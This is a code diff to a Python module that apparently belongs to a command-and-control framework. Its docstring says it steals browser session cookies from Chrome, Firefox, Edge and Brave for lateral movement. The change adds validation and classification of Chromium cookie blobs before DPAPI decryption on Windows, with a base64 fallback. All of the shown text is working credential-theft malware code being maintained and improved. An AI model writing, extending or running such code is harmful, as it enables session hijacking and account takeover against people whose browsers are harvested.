@@ -1,10 +1,11 @@
 """Browser cookie extraction — steal session cookies for lateral movement.
 Supports Chrome, Firefox, Edge, Brave across Linux, macOS, Windows.
 
-Firefox stores cookie values in plaintext. Chromium-family cookie values go
-through the shared `_platform_data.unprotect()` interface, which decrypts
-legacy DPAPI blobs on Windows; on Linux and macOS, and for modern AES-GCM
-blobs, decryption is unavailable and the value is returned base64-encoded.
+Firefox stores cookie values in plaintext. Chromium-family cookie values are
+validated by `_browser_formats` and legacy blobs go through the shared
+`_platform_data.unprotect()` interface, which decrypts legacy DPAPI blobs on
+Windows. Versioned `v10`/`v11` blobs, and values on Linux/macOS where key
+derivation is not implemented, are returned base64-encoded.
 """
 
 import base64
@@ -17,6 +18,7 @@ from collections.abc import Iterator
 from contextlib import contextmanager
 from typing import Any
 
+from c2.modules._browser_formats import validate_encrypted_value
 from c2.modules._platform_data import unprotect
 
 
@@ -98,18 +100,25 @@ def harvest_all(domain_filter: str | None = None) -> str:
     return "\n\n".join(results)
 
 
-def _decrypt_chrome_cookie(encrypted_value: bytes) -> str:
+def _decrypt_chrome_cookie(encrypted_value: object) -> str:
     """Decode a Chromium cookie value, falling back to base64 of the blob.
 
-    The shared platform interface handles legacy Windows DPAPI blobs. When it
-    reports success the plaintext is returned; otherwise (Linux/macOS,
-    unavailable DPAPI, malformed or modern AES-GCM blobs) the ciphertext is
-    returned base64-encoded, preserving the existing output format.
+    Values are first validated and classified by `_browser_formats`. Recognised
+    `v10`/`v11` blobs are not passed to the legacy DPAPI path; they and invalid
+    values fall back to base64 of the available bytes. Legacy values use the
+    shared platform interface, returning plaintext on DPAPI success and base64
+    otherwise so the existing output format is preserved.
     """
-    result = unprotect(encrypted_value)
+    validation = validate_encrypted_value(encrypted_value)
+    if validation.value is None:
+        return ""
+    if not validation.is_legacy:
+        return base64.b64encode(validation.value).decode()
+
+    result = unprotect(validation.value)
     if result.ok and result.value is not None:
         return result.value
-    return base64.b64encode(encrypted_value).decode()
+    return base64.b64encode(validation.value).decode()
 
 
 def harvest_chrome(domain_filter: str | None = None) -> str:
